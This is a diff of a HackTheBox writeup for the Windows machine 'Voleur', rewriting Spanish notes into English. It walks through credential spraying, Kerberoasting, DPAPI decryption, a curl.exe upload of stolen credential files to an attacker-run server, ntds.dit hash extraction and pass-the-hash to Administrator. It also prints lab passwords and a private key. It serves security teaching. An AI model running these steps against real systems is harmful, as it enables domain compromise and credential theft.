@@ -1,23 +1,30 @@
 ---
-hidden: true
+description: >-
+  Voleur HackTheBox Medium Windows writeup covering SMB enumeration, Excel
+  credential recovery, targeted Kerberoasting, DPAPI decryption, SSH key access,
+  and Active Directory backup extraction.
 icon: microsoft
 ---
 
-# Voleur
+# Voleur HackTheBox Writeup: Kerberoasting, DPAPI and AD Backups
 
 {% embed url="https://app.hackthebox.com/machines/voleur" %}
 
 {% hint style="warning" %}
 **Skills:**
 
-*
+* SMB enumeration and Excel credential recovery
+* Active Directory enumeration with BloodHound
+* Targeted Kerberoasting and Kerberos ticket authentication
+* Restoring disabled Active Directory accounts
+* DPAPI credential decryption and Active Directory backup extraction
 {% endhint %}
 
 As is common in real life Windows pentests, you will start the Voleur box with credentials for the following account: ryan.naylor / HollowOct31Nyt
 
-## Reconnaissance&#x20;
+## Reconnaissance
 
-ceation esapce de travail
+Create a workspace:
 
 ```bash
 mkt {nmap,content,script,exploit}
@@ -27,19 +34,19 @@ ping -c 1 10.129.232.130
 
 <figure><img src="../../.gitbook/assets/image (2997).png" alt=""><figcaption></figcaption></figure>
 
-vamos as scan nmap
+Run a full TCP port scan:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.129.232.130 -oG allPorts
 ```
 
-hay todos estos puertos
+The scan identifies the following open ports:
 
 > 53,88,135,139,389,445,464,593,636,2222,3268,3269,5985,9389,49664,49668,58565,58566,58577,58585,58604
 
 <figure><img src="../../.gitbook/assets/image (2998).png" alt=""><figcaption></figcaption></figure>
 
-scan versiones
+Enumerate service versions:
 
 ```bash
 nmap -sCV -p53,88,135,139,389,445,464,593,636,2222,3268,3269,5985,9389,49664,49668,58565,58566,58577,58585,58604 10.129.232.130 -oN targeted
@@ -47,19 +54,19 @@ nmap -sCV -p53,88,135,139,389,445,464,593,636,2222,3268,3269,5985,9389,49664,496
 
 <figure><img src="../../.gitbook/assets/image (2999).png" alt=""><figcaption></figcaption></figure>
 
-vmaos a poner el hostse netc hos
+Add the target hostnames to `/etc/hosts`:
 
 ```bash
 echo '10.129.232.130 dc.voleur.htb voleur.htb' >> /etc/hosts
 ```
 
-vemos que nos nos podemos auth desde smb ni kerberos y hay bastantes prob asi que vammso a sincronizar la hora primero de todo
+SMB and Kerberos authentication initially fail because of clock skew. Synchronize the local time with the domain controller:
 
 ```bash
 faketime "$(rdate -n 10.129.232.130 -p | awk '{print $2, $3, $4}' | date -f - "+%Y-%m-%d %H:%M:%S")" zsh
 ```
 
-despues vamos a poner estaconifig en kerberos /etc/krb5.conf
+Configure Kerberos in `/etc/krb5.conf`:
 
 ```bash
 [libdefaults]
@@ -78,13 +85,13 @@ despues vamos a poner estaconifig en kerberos /etc/krb5.conf
     voleur.htb = VOLEUR.HTB
 ```
 
-vamos a recuperar el TGT de mi usuario
+Request a TGT for the initial account:
 
 ```bash
 getTGT.py 'voleur.htb/ryan.naylor:HollowOct31Nyt' -dc-ip 10.129.232.130
 ```
 
-y exportamos el ticket&#x20;
+Export the ticket:
 
 ```bash
 export KRB5CCNAME=/workspace/content/ryan.naylor.ccache
@@ -92,17 +99,17 @@ export KRB5CCNAME=/workspace/content/ryan.naylor.ccache
 
 <figure><img src="../../.gitbook/assets/image (3000).png" alt=""><figcaption></figcaption></figure>
 
-y nos conectmoas&#x20;
+Connect to the target:
 
 ```bash
 smbclient.py -k -no-pass VOLEUR.HTB/ryan.naylor@dc.voleur.htb
 ```
 
-y despues usaremos smbclient.py para conectarnsde impacket
+Use Impacket's `smbclient.py` to enumerate the available shares.
 
 <figure><img src="../../.gitbook/assets/image (3001).png" alt=""><figcaption></figcaption></figure>
 
-con el comando siguientes listamos los shares disponibles y vmeos que hay la carpteta IT, HR y Finance y solo tenemeos acceso a la carpeta IT
+List the available shares. The target exposes `IT`, `HR`, and `Finance`. The current account can access only `IT`:
 
 ```bash
 shares
@@ -112,7 +119,7 @@ use IT
 
 <figure><img src="../../.gitbook/assets/image (3011).png" alt=""><figcaption></figcaption></figure>
 
-hay un archivo Access\_Review.xlsx que vamos a recuperar&#x20;
+The share contains `Access_Review.xlsx`. Download it:
 
 ```bash
 get Access_Review.xlsx
@@ -120,17 +127,17 @@ get Access_Review.xlsx
 
 <figure><img src="../../.gitbook/assets/image (3016).png" alt=""><figcaption></figcaption></figure>
 
-si intetmoas abrirlo vmeos que tien contraseña
+The workbook is password protected.
 
 <figure><img src="../../.gitbook/assets/image (3019).png" alt=""><figcaption></figcaption></figure>
 
-vamos a usar office to jogn para crack
+Use `office2john.py` to extract a crackable hash:
 
 ```bash
 office2john.py Access_Review.xlsx
 ```
 
-nos devuelve este hash
+This returns the following hash:
 
 {% code overflow="wrap" %}
 ```bash
@@ -138,7 +145,7 @@ Access_Review.xlsx:$office$*2013*100000*256*16*a80811402788c037b50df976864b33f5*
 ```
 {% endcode %}
 
-y crackeamos&#x20;
+Crack the hash:
 
 {% code overflow="wrap" %}
 ```bash
@@ -146,15 +153,15 @@ john --wordlist=`fzf-wordlists` hash
 ```
 {% endcode %}
 
-la contraseña era football1
+The password is `football1`.
 
 <figure><img src="../../.gitbook/assets/image (3028).png" alt=""><figcaption></figcaption></figure>
 
-y vemoa quhe hay el contneido siguiente hay users contraseñas&#x20;
+The workbook contains usernames and passwords.
 
 <figure><img src="../../.gitbook/assets/image (3029).png" alt=""><figcaption></figcaption></figure>
 
-en este caos estos users
+The usernames are:
 
 {% code overflow="wrap" %}
 ```bash
@@ -167,7 +174,7 @@ Administrator
 ```
 {% endcode %}
 
-y estas pass
+The passwords are:
 
 {% code overflow="wrap" %}
 ```bash
@@ -177,9 +184,7 @@ N5pXyW1VqM7CZ8
 ```
 {% endcode %}
 
-vamos a probar todos los usuarios a ver si hay esta password&#x20;
-
-vamos a hacerr brute force&#x20;
+Test each username and password combination:
 
 {% code overflow="wrap" %}
 ```bash
@@ -187,7 +192,7 @@ nxc smb 10.129.232.130 -u users -p passwords -k --continue-on-success
 ```
 {% endcode %}
 
-y encontramos ods cuentas vlaidas&#x20;
+Two valid service accounts are identified:
 
 > svc\_ldap:M1XyC9pW7qT5Vn
 >
@@ -195,7 +200,9 @@ y encontramos ods cuentas vlaidas&#x20;
 
 <figure><img src="../../.gitbook/assets/image (3030).png" alt=""><figcaption></figcaption></figure>
 
-vamos a lanzar un bloodhound&#x20;
+### Active Directory enumeration
+
+Collect Active Directory data with BloodHound:
 
 {% code overflow="wrap" %}
 ```bash
@@ -203,11 +210,11 @@ bloodhound-python -u ryan.naylor -p HollowOct31Nyt -k -ns 10.129.232.130 -c All 
 ```
 {% endcode %}
 
-y vemos que el usuario svc ldap puede write spn al user svc winrm y generic wirte al usuario lacey miller&#x20;
+BloodHound shows that `svc_ldap` can write an SPN on `svc_winrm`. It also has `GenericWrite` over `lacey.miller`.
 
 <figure><img src="../../.gitbook/assets/image (3031).png" alt=""><figcaption></figcaption></figure>
 
-vamos a kerberoas al usuario svc win rm y lacey miler
+Perform targeted Kerberoasting against `svc_winrm` and `lacey.miller`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -217,7 +224,7 @@ targetedKerberoast.py -k --no-pass -d 'voleur.htb' --dc-host dc.voleur.htb
 
 <figure><img src="../../.gitbook/assets/image (3032).png" alt=""><figcaption></figcaption></figure>
 
-crackeamos&#x20;
+Crack the captured hash:
 
 {% code overflow="wrap" %}
 ```bash
@@ -225,11 +232,13 @@ john --wordlist=`fzf-wordlists` hashes
 ```
 {% endcode %}
 
-y lapass es de svc winrm  AFireInsidedeOzarctica980219afi
+The `svc_winrm` password is `AFireInsidedeOzarctica980219afi`.
 
 <figure><img src="../../.gitbook/assets/image (3033).png" alt=""><figcaption></figcaption></figure>
 
-vamos a recuperar el TGT  de este usuario svc\_winrm
+### Initial access
+
+Request a TGT for `svc_winrm`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -239,7 +248,7 @@ export KRB5CCNAME=svc_winrm.ccache
 ```
 {% endcode %}
 
-vamos a conectarnos y recupermoas el flag
+Connect as `svc_winrm` and retrieve the user flag:
 
 {% code overflow="wrap" %}
 ```bash
@@ -249,27 +258,27 @@ evil-winrm -i dc.voleur.htb -u svc_winrm -r voleur.htb -k svc_winrm.ccache
 
 <figure><img src="../../.gitbook/assets/image (3036).png" alt=""><figcaption></figcaption></figure>
 
-vemos que este ususrio esta en el gurpo restore users
+This account belongs to the `Restore Users` group.
 
 <figure><img src="../../.gitbook/assets/image (3040).png" alt=""><figcaption></figcaption></figure>
 
-y tambien vemos que en el directorio de home hay un usuario todd.wolfe&#x20;
+The home directory also contains data for `todd.wolfe`.
 
 <figure><img src="../../.gitbook/assets/image (3041).png" alt=""><figcaption></figcaption></figure>
 
-vmaos a restart este usuario&#x20;
+Restore the disabled `todd.wolfe` account:
 
 {% code overflow="wrap" %}
-```
+```bash
 ldap_shell.py voleur.htb/svc_ldap@dc.voleur.htb -no-pass -k
 ```
 {% endcode %}
 
-que en el xcel nos decia que estava desactivado&#x20;
+The Excel workbook confirms that this account is disabled.
 
 <figure><img src="../../.gitbook/assets/image (3042).png" alt=""><figcaption></figcaption></figure>
 
-y tenea esta contrasea
+It also provides the following password:
 
 {% code overflow="wrap" %}
 ```bash
@@ -285,7 +294,7 @@ bloodyAD --host dc.voleur.htb -d voleur.htb -u 'svc_ldap' -p 'M1XyC9pW7qT5Vn' -k
 
 <figure><img src="../../.gitbook/assets/image (3043).png" alt=""><figcaption></figcaption></figure>
 
-Y vemos que se ha activado
+The account is now enabled:
 
 {% code overflow="wrap" %}
 ```bash
@@ -295,7 +304,7 @@ nxc ldap 10.129.232.130 -u 'todd.wolfe' -p 'NightT1meP1dg3on14' -k
 
 <figure><img src="../../.gitbook/assets/image (3044).png" alt=""><figcaption></figcaption></figure>
 
-recupermoas el TGT
+Request a TGT:
 
 {% code overflow="wrap" %}
 ```bash
@@ -305,7 +314,7 @@ export KRB5CCNAME=/workspace/content/TGT/todd.wolfe.ccache
 ```
 {% endcode %}
 
-y nos conectmoas
+Connect as `todd.wolfe`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -313,11 +322,13 @@ evil-winrm -i dc.voleur.htb -u todd.wolfe -r voleur.htb -k todd.wolfe.ccache
 ```
 {% endcode %}
 
-vemos que en la caprtea IT hay una caprte secon line support con un arcgived user con los ficheor de mi usairoo que estaba archivado&#x20;
+### DPAPI credential recovery
+
+The `IT` share contains a `Second-Line Support` directory. It includes archived files for `todd.wolfe`.
 
 <figure><img src="../../.gitbook/assets/image (3045).png" alt=""><figcaption></figcaption></figure>
 
-y si vamos a esta ruta tendriamos el archivo las credentials
+The following paths contain DPAPI credential files:
 
 {% code overflow="wrap" %}
 ```bash
@@ -326,14 +337,14 @@ C:\IT\Second-Line Support\Archived Users\todd.wolfe\Appdata\ROaming\Microsoft\Cr
 ```
 {% endcode %}
 
-que equivale a esto
+These files are:
 
 * DFBE70A7E5CC19A398EBF1B96859CE5D
 * 772275FAD58525253490A9B0039791D3
 
 <figure><img src="../../.gitbook/assets/image (3046).png" alt=""><figcaption></figcaption></figure>
 
-y despues la key&#x20;
+Locate the associated DPAPI master key:
 
 {% code overflow="wrap" %}
 ```bash
@@ -341,7 +352,7 @@ ls -r -force .\Roaming\Microsoft\Protect\ | ? { $_.Name -notin $('CREDHIST', 'Pr
 ```
 {% endcode %}
 
-y contramos esto&#x20;
+This returns the following master key file:
 
 {% code overflow="wrap" %}
 ```bash
@@ -351,7 +362,7 @@ C:\IT\Second-Line Support\Archived Users\todd.wolfe\Appdata\Roaming\Microsoft\Pr
 
 <figure><img src="../../.gitbook/assets/image (3047).png" alt=""><figcaption></figcaption></figure>
 
-nso lo tramemos a nuestro equipo
+Start an upload server on the attacking host:
 
 {% code overflow="wrap" %}
 ```bash
@@ -359,7 +370,7 @@ python3 -m uploadserver 8000
 ```
 {% endcode %}
 
-y lo tranferimos
+Transfer the credential files and master key:
 
 {% code overflow="wrap" %}
 ```bash
@@ -373,7 +384,7 @@ curl.exe -F 'files=@C:\IT\Second-Line Support\Archived Users\todd.wolfe\Appdata\
 
 <figure><img src="../../.gitbook/assets/image (3048).png" alt=""><figcaption></figcaption></figure>
 
-y recuperamos el sid asi S-1-5-21-3927696377-1337352550-2781715495-1110
+Retrieve the SID, `S-1-5-21-3927696377-1337352550-2781715495-1110`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -381,7 +392,7 @@ whoami /all
 ```
 {% endcode %}
 
-consegumios la key&#x20;
+Use the master key file, password, and SID to recover the DPAPI key:
 
 {% code overflow="wrap" %}
 ```bash
@@ -389,27 +400,27 @@ dpapi.py masterkey -file 08949382-134f-4c63-b93c-ce52efc0aa88 -password 'NightT1
 ```
 {% endcode %}
 
-cosengu,os esta key&#x20;
+This returns the following key:
 
 * 0xd2832547d1d5e0a01ef271ede2d299248d1cb0320061fd5355fea2907f9cf879d10c9f329c77c4fd0b9bf83a9e240ce2b8a9dfb92a0d15969ccae6f550650a83
 
 <figure><img src="../../.gitbook/assets/image (3049).png" alt=""><figcaption></figcaption></figure>
 
-y ahora desncriptamos
+Decrypt the credential file:
 
 {% code overflow="wrap" %}
-```
+```bash
 dpapi.py credential -file 772275FAD58525253490A9B0039791D3 -key '0xd2832547d1d5e0a01ef271ede2d299248d1cb0320061fd5355fea2907f9cf879d10c9f329c77c4fd0b9bf83a9e240ce2b8a9dfb92a0d15969ccae6f550650a83'
 ```
 {% endcode %}
 
-y obtenemso la password&#x20;
+This reveals the following credentials:
 
 * jeremy.combs:qT3V9pLXyN7W4m
 
 <figure><img src="../../.gitbook/assets/image (3050).png" alt=""><figcaption></figcaption></figure>
 
-y nos conetamos&#x20;
+Connect as `jeremy.combs`:
 
 {% code overflow="wrap" %}
 ```bash
@@ -417,11 +428,11 @@ evil-winrm -i dc.voleur.htb -u jeremy.combs -r voleur.htb -k jeremy.combs.ccache
 ```
 {% endcode %}
 
-en la carpteta IT vremos que en Third-Line Support hay 3 arcghivos y una clave id rsa
+The `IT\Third-Line Support` directory contains three files, including an `id_rsa` private key.
 
 <figure><img src="../../.gitbook/assets/image (3051).png" alt=""><figcaption></figcaption></figure>
 
-esta es la id\_rsa
+The `id_rsa` file contains:
 
 {% code overflow="wrap" %}
 ```bash
@@ -466,7 +477,7 @@ RveMEYlXZqvJ9PAAAADXN2Y19iYWNrdXBAREMBAgMEBQ==
 ```
 {% endcode %}
 
-vamos a probasr todos los uusarios
+Test the private key against each known user:
 
 {% code overflow="wrap" %}
 ```bash
@@ -485,9 +496,9 @@ done < users
 ```
 {% endcode %}
 
-es del usuario svc\_backup&#x20;
+The private key belongs to `svc_backup`.
 
-y nos conectrmoas
+Connect over SSH:
 
 {% code overflow="wrap" %}
 ```bash
@@ -495,3 +506,78 @@ ssh svc_backup@10.129.232.130 -p 2222 -i id_rsa
 ```
 {% endcode %}
 
+### Backup extraction
+
+The `/mnt/c/IT/Third-Line Support/Backups` directory is now accessible. It contains both registry and Active Directory backups.
+
+<figure><img src="../../.gitbook/assets/image.png" alt=""><figcaption></figcaption></figure>
+
+The registry backup contains the `SYSTEM` hive:
+
+{% code overflow="wrap" %}
+```bash
+/mnt/c/IT/Third-Line Support/Backups/registry/SYSTEM
+```
+{% endcode %}
+
+The Active Directory backup contains `ntds.dit`:
+
+{% code overflow="wrap" %}
+```bash
+/mnt/c/IT/Third-Line Support/Backups/Active Directory/ntds.dit
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (1).png" alt=""><figcaption></figcaption></figure>
+
+Download both files:
+
+{% code overflow="wrap" %}
+```bash
+scp -P 2222 -i id_rsa 'svc_backup@10.129.232.130:/mnt/c/IT/Third-Line Support/Backups/registry/SYSTEM' /workspace/content/
+
+scp -P 2222 -i id_rsa 'svc_backup@10.129.232.130:/mnt/c/IT/Third-Line Support/Backups/Active Directory/ntds.dit' /workspace/content/
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (2).png" alt=""><figcaption></figcaption></figure>
+
+Extract the account hashes:
+
+{% code overflow="wrap" %}
+```bash
+secretsdump -ntds ntds.dit -system SYSTEM local
+```
+{% endcode %}
+
+This reveals the Administrator NTLM hash.
+
+<figure><img src="../../.gitbook/assets/image (3).png" alt=""><figcaption></figcaption></figure>
+
+Request an Administrator TGT using the hash:
+
+{% code overflow="wrap" %}
+```bash
+getTGT.py -hashes :e656e07c56d831611b577b160b259ad2 voleur.htb/Administrator -dc-ip 10.129.232.130
+```
+{% endcode %}
+
+Export the ticket:
+
+```bash
+export KRB5CCNAME=/workspace/content/Administrator.ccache
+```
+
+Connect as Administrator:
+
+{% code overflow="wrap" %}
+```bash
+evil-winrm -i dc.voleur.htb -u Administrator -r voleur.htb -k Administrator.ccache
+```
+{% endcode %}
+
+<figure><img src="../../.gitbook/assets/image (4).png" alt=""><figcaption></figcaption></figure>
+
+Retrieve the root flag:
+
+<figure><img src="../../.gitbook/assets/image (5).png" alt=""><figcaption></figcaption></figure>
